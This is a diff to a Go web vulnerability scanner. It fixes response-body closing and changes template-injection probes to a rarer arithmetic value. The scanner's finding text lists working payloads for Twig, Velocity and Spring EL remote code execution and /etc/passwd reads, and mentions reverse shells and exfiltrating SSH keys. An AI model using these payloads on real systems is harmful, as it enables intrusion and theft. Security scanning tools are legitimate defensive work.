@@ -187,8 +187,8 @@ func (s *Scanner) checkOAuthCSRF(target string, client *http.Client) []Finding {
 		if err != nil {
 			continue
 		}
-		defer resp.Body.Close()
 		b, _ := io.ReadAll(io.LimitReader(resp.Body, 8192))
+		resp.Body.Close()
 		body := string(b)
 		if resp.StatusCode >= 400 {
 			continue
@@ -231,8 +231,8 @@ func (s *Scanner) checkOAuthOpenRedirect(target string, client *http.Client) []F
 		if err != nil {
 			continue
 		}
-		defer resp.Body.Close()
 		loc := resp.Header.Get("Location")
+		resp.Body.Close()
 		if strings.Contains(loc, "evil.example.com") {
 			return []Finding{{
 				CheckName:  "oauth-redirect-uri",
@@ -396,8 +396,8 @@ func (s *Scanner) checkMassAssignment(target string, client *http.Client) []Find
 // ============================================================
 
 func (s *Scanner) checkSSTITwig(target string, client *http.Client) []Finding {
-	payload := "{{7*'7'}}"
-	expected := "49"
+	payload := "{{1291*1291}}"
+	expected := "1666681"
 	testURL := injectParam(target, "q", payload)
 	body, _, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, expected) {
@@ -417,7 +417,7 @@ func (s *Scanner) checkSSTITwig(target string, client *http.Client) []Finding {
 				"Use Twig sandbox mode. Validate and sanitise all template variables.",
 			PoC: fmt.Sprintf("curl '%s'", testURL),
 			ExploitSteps: []string{
-				"1. Confirm SSTI: inject {{7*'7'}} — output 49 confirms Twig",
+				"1. Confirm SSTI: inject {{1291*1291}} — output 1666681 confirms Twig",
 				"2. Escalate to file read: {{'/etc/passwd'|file_get_contents}}",
 				"3. RCE chain: {{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}",
 				"4. Exfiltrate /etc/passwd, SSH keys, or execute reverse shell payload",
@@ -430,8 +430,8 @@ func (s *Scanner) checkSSTITwig(target string, client *http.Client) []Finding {
 }
 
 func (s *Scanner) checkSSTIVelocity(target string, client *http.Client) []Finding {
-	payload := "#set($x=7*7)${x}"
-	expected := "49"
+	payload := "#set($x=1291*1291)${x}"
+	expected := "1666681"
 	testURL := injectParam(target, "q", payload)
 	body, _, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, expected) {
@@ -451,7 +451,7 @@ func (s *Scanner) checkSSTIVelocity(target string, client *http.Client) []Findin
 				"Run Velocity in secure/restricted mode. Sanitise all template variables.",
 			PoC: fmt.Sprintf("curl '%s'", testURL),
 			ExploitSteps: []string{
-				"1. Confirm: inject #set($x=7*7)${x} — output 49 confirms Velocity",
+				"1. Confirm: inject #set($x=1291*1291)${x} — output 1666681 confirms Velocity",
 				"2. RCE: #set($e=$class.forName('java.lang.Runtime').getMethod('exec',''.class).invoke($class.forName('java.lang.Runtime').getMethod('getRuntime').invoke(null),'id'))",
 				"3. Read output via reflection: convert InputStream to String",
 				"4. Use ysoserial VELOCITY gadget chain for cleaner exploitation",
@@ -545,10 +545,11 @@ func (s *Scanner) checkNoSQLMongoDB(target string, client *http.Client) []Findin
 }
 
 func (s *Scanner) checkSpringELInjection(target string, client *http.Client) []Finding {
-	payload := "${7*7}"
+	payload := "${1291*1291}"
+	expected := "1666681"
 	testURL := injectParam(target, "name", payload)
 	body, _, err := doGet(client, testURL)
-	if err == nil && strings.Contains(body, "49") {
+	if err == nil && strings.Contains(body, expected) {
 		cves := LookupCVEs("spring-el-injection", s.CVEDBPath)
 		return []Finding{{
 			CheckName:  "spring-el-injection",
@@ -558,7 +559,7 @@ func (s *Scanner) checkSpringELInjection(target string, client *http.Client) []F
 			URL:        testURL,
 			Parameter:  "name",
 			Payload:    payload,
-			Evidence:   "Spring EL expression ${7*7} evaluated to 49",
+			Evidence:   "Spring EL expression ${1291*1291} evaluated to " + expected,
 			Description: "Spring Expression Language (SpEL) injection: user input is evaluated as a SpEL expression, " +
 				"leading to RCE via T(java.lang.Runtime).getRuntime().exec() or reflection gadgets.",
 			Remediation: "Never evaluate user input as SpEL expressions. " +
@@ -566,7 +567,7 @@ func (s *Scanner) checkSpringELInjection(target string, client *http.Client) []F
 				"Upgrade Spring Framework (CVE-2018-1270 requires 5.0.5+, CVE-2022-22963 requires 5.3.18+).",
 			PoC: fmt.Sprintf("curl '%s'", testURL),
 			ExploitSteps: []string{
-				"1. Confirm: inject ${7*7} — output 49 confirms SpEL evaluation",
+				"1. Confirm: inject ${1291*1291} — output 1666681 confirms SpEL evaluation",
 				"2. RCE: ${T(java.lang.Runtime).getRuntime().exec('id')}",
 				"3. Read output: ${new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec('id').getInputStream()).useDelimiter('\\\\A').next()}",
 				"4. Alternatively trigger via HTTP header in Spring Cloud Function (CVE-2022-22963)",
